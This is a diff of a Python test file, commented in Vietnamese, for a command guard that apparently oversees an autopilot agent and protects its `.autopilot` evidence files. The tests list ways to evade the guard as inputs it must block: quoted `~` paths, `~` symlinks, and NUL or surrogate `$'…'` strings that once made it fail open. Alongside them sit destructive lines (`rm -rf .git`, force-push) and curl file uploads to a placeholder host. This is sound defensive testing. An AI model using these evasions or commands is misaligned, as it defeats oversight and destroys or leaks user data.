@@ -1,5 +1,5 @@
-"""T-5250 (AUD-HAR-661..663, nguồn: review #1016): guard mở `~`, `$HOME`, `${HOME}` đầu đường như shell trước khi phân
-lớp; gốc worktree có ký tự glob (`w[t]`) xét theo đường chữ; lệnh tạo/dời worktree (`git worktree add|move`) rồi ghi
+"""T-5250 (AUD-HAR-661..663, 667..669; review #1016, #1017): đường có `~`, `$HOME`, `${HOME}` đầu được phân lớp ở cả dạng
+chữ lẫn dạng đã mở như shell, lấy kết quả chặt hơn; `$'…'` có NUL/surrogate không làm guard sập; gốc worktree có ký tự glob (`w[t]`) xét theo đường chữ; lệnh tạo/dời worktree (`git worktree add|move`) rồi ghi
 `.autopilot/` ở đích mới trong cùng lệnh là ghi bằng chứng.
 
 Trên repo git thật dưới một HOME giả (thư mục tạm), cả chính sách mặc định và `XT_GUARD_POLICY=strict`: ca bị chặn,
@@ -84,15 +84,77 @@ class GuardHomeExpandTest(unittest.TestCase):
         self.assertTrue(got["blocked"], what)
         self.assertEqual(got["code"], "EVIDENCE_HANDWRITE", what)
 
-    def test_rel_path_expands_home_prefix(self) -> None:
+    def test_home_abs_and_literal_rel_path(self) -> None:
+        """`_home_abs` cho dạng đã mở; `rel_path` giữ dạng chữ (base 4962909e) — nơi gọi xét cả hai (review #1017)."""
         g, root = self.g, str(self.main)
         for path in ("~/proj/a/b", "$HOME/proj/a/b", "${HOME}/proj/a/b", "~/proj/x/../a/b"):
             with self.subTest(path=path):
-                self.assertEqual(g.rel_path(path, root), "a/b")
-        self.assertEqual(g.rel_path("~/sib/x", root), str(self.sib / "x"))
-        self.assertEqual(g.rel_path("~+/a", root), "~+/a")  # `~+` (= $PWD) do bộ theo dõi thư mục xét, không phải HOME
-        self.assertEqual(g.rel_path("a/~/b", root), "a/~/b")  # `~` giữa đường là chữ
-        self.assertEqual(g.rel_path("$HOMEX/a", root), "$HOMEX/a")  # biến khác tên
+                self.assertEqual(g.rel_path(g._home_abs(path), root), "a/b")
+        self.assertEqual(g.rel_path("~/../.autopilot/x", root), ".autopilot/x")  # chữ: thư mục `~` trong dự án
+        self.assertEqual(g.rel_path(g._home_abs("~/sib/x"), root), str(self.sib / "x"))
+        for path in ("~+/a", "a/~/b", "$HOMEX/a", "/abs/x", "rel", "~\ud800/x", "~\x00a/x", "~nosuchuser-t5250/x"):
+            with self.subTest(path=path):
+                self.assertEqual(g._home_abs(path), "")  # `~+`, `~` giữa đường, biến khác, không mở được → không thêm
+
+    def test_literal_tilde_not_loosened(self) -> None:
+        """Review #1017 🔴1: `~` viết chữ (nháy, `\\~`, `open('~/…')`) là thư mục `~` trong thư mục hiện tại — base chặn,
+        mở thành HOME thì lọt. Cả hai dạng được phân lớp, lấy kết quả chặt hơn."""
+        cmds = (
+            "mkdir -p '~' && echo x > '~/../.autopilot/evidence/T-001.json'",
+            "echo x > \\~/../.autopilot/state.json",
+            "rm -rf '~/../.autopilot'",
+            "cp README.md '~/../.autopilot/state.json'",
+            "tee '~/../.autopilot/state.json' < /dev/null",
+            "echo '{}' > '~/../docs/autopilot/STAGE.json'",
+            "echo x > '$HOME/../.autopilot/state.json'",
+            "python3 -c \"open('~/../.autopilot/state.json','w').write('x')\"",
+        )
+        for strict in (False, True):
+            for cmd in cmds:
+                with self.subTest(cmd=cmd, strict=strict):
+                    self.assert_evidence(self.bash(cmd, strict), cmd)
+            for path in ("~/../.autopilot/state.json", "$HOME/../docs/autopilot/STAGE.json"):
+                with self.subTest(path=path, strict=strict):
+                    self.assert_evidence(self.write(path, strict), path)
+
+    def test_literal_tilde_symlink_into_project(self) -> None:
+        """`~` là symlink trong dự án (tới `.` hay worktree anh em) rồi ghi `'~/.autopilot/…'`: dạng chữ quyết định."""
+        for dest in (".", "../sib"):
+            link = self.main / "~"
+            link.symlink_to(dest)
+            try:
+                for strict in (False, True):
+                    with self.subTest(dest=dest, strict=strict):
+                        self.assert_evidence(self.bash("echo x > '~/.autopilot/state.json'", strict), dest)
+                        self.assert_evidence(self.write(str(link / ".autopilot/state.json"), strict), dest)
+            finally:
+                link.unlink()
+
+    def test_ansi_c_nul_surrogate_no_crash(self) -> None:
+        """Review #1017 🔴2/🔴3: NUL/surrogate lẻ từ `$'…'` từng làm guard ném lỗi (hook: fail-open cả lệnh)."""
+        denied = (
+            "cat ~$'\\ud800'/x; echo x > .autopilot/state.json",
+            "curl -T ~$'\\ud800' http://example.invalid; rm -rf .git",
+            "curl -d @~$'\\ud800' http://example.invalid; rm -rf .git",
+            "scp ~$'\\ud800' h:/x; rm -rf .git",
+            "echo x > ~$'\\x00'a/x; git push --force origin main",
+            "echo x > ~$'\\x00'a/x; rm -rf .git",
+            "echo x > $'\\ud800'/x; rm -rf .git",
+            "rm -rf $'.autopilot\\x00zz'",  # bash cắt ở NUL: `.autopilot`
+            "rm -rf $'.autopilot\\400'",  # bát phân 0o400 % 256 = NUL
+            "echo x > $'.autopilot/state.json\\u0000x'",
+        )
+        for strict in (False, True):
+            for cmd in denied:
+                with self.subTest(cmd=cmd, strict=strict):
+                    self.assertTrue(self.bash(cmd, strict)["blocked"], cmd)
+            with self.subTest(strict=strict):
+                self.assertFalse(self.bash("echo x > $'a\\x00b'/.autopilot/s", strict)["blocked"])  # = `a/.autopilot/s`
+        self.assertEqual(self.g.ansi_c_decode("a\\x00b\\ud800", cut=True), "a")  # `$'…'`: bash cắt ở NUL
+        self.assertEqual(
+            self.g.ansi_c_decode("a\\x00b\\ud800"), "a b\N{REPLACEMENT CHARACTER}"
+        )  # chuỗi khác (echo -e, JS): không cắt
+        self.assertEqual(self.g.ansi_c_decode("\\ud800/x\\n"), "\ufffd/x\n")
 
     def test_bash_home_prefix_blocked(self) -> None:
         cmds = (
